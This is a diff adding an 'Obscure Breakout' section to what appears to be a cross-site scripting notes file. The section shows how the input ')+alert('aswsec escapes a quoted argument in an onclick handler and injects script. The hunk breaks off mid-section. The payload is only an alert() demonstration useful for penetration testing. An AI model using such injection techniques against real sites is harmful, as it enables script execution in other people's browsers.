@@ -65,6 +65,20 @@ Sometimes you can't reconstruct but you can make the Javascript right
 Don't forget %0D%0A if you need a new line and it renders as a new line
 
 ## Obscure Breakout
+Can you break out of a function call in an element? Are you limited to just a few characters? Try the following concept.
+
+This could be your element that you can break:
+```html
+<a href="#" onclick="somefunction('DataRenderedNotSanitized');">Good Times</a>
+```
+Maybe your input allows you to inject the following:
+```JavaScript
+')+alert('aswsec
+```
+This would lead to
+```html
+<a href="#" onclick="somefunction('DataRenderedNotSanitized')+alert('aswsec');">Good Times</a>
+```
 If you copy the two alerts and paste into the Console of the web browser, execute and get NaN
 ```html
 EXTREMELY Useful if you can't use ; or // to escape your function calls. You may have to
